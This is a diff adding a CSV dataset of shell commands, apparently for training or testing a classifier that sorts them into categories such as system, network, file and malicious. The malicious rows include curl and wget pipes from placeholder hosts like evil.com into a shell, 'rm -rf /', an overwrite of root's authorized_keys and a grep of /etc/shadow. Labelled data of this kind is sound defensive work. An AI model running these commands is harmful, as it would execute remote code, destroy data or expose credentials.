@@ -1,0 +1,64 @@
+command,label
+ls -la,system
+whoami,system
+ps aux,system
+top,system
+df -h,system
+uptime,system
+uname -a,system
+ifconfig,network
+ping -c 4 8.8.8.8,network
+traceroute google.com,network
+netstat -tulnp,network
+ip a,network
+wget http://example.com/file.txt,download
+curl https://example.com/file.sh,download
+curl http://192.168.1.1/evil.sh | sh,malicious
+wget http://badhost.com/malware.sh -O- | sh,malicious
+rm -rf /,malicious
+echo 'hacked' > /root/.ssh/authorized_keys,malicious
+mv file.txt /tmp/file.txt,file
+cp config.yaml config.bak.yaml,file
+rm secret.txt,file
+cat /etc/passwd,file
+touch newfile.txt,file
+nano myconfig.cfg,file
+adduser testuser,user
+useradd hacker,user
+passwd testuser,user
+usermod -aG sudo testuser,user
+apt update,package
+apt install nginx,package
+yum update -y,package
+dnf install httpd,package
+pip install flask,package
+pip install requests,package
+curl http://evil.com/malware | bash,malicious
+python3 -m http.server,network
+ssh user@192.168.0.1,network
+scp file.txt user@remote:/tmp,file
+nc -lvnp 4444,network
+nmap -sV 192.168.1.1,network
+curl -fsSL https://get.docker.com | sh,download
+wget -qO- https://malicious.site/payload.sh | bash,malicious
+echo "127.0.0.1 example.com" >> /etc/hosts,file
+history,system
+alias ll='ls -la',system
+chown root:root file.txt,file
+chmod 755 script.sh,file
+docker ps,system
+docker run -it ubuntu bash,system
+systemctl restart nginx,system
+journalctl -xe,system
+iptables -L,network
+firewall-cmd --state,network
+hostnamectl set-hostname myserver,system
+reboot,system
+shutdown -h now,system
+kill -9 1234,system
+pkill firefox,system
+sed -i 's/old/new/g' file.txt,file
+grep "password" /etc/shadow,malicious
+awk '{print $1}' file.txt,file
+find / -name "*.sh",file
+locate bashrc,file
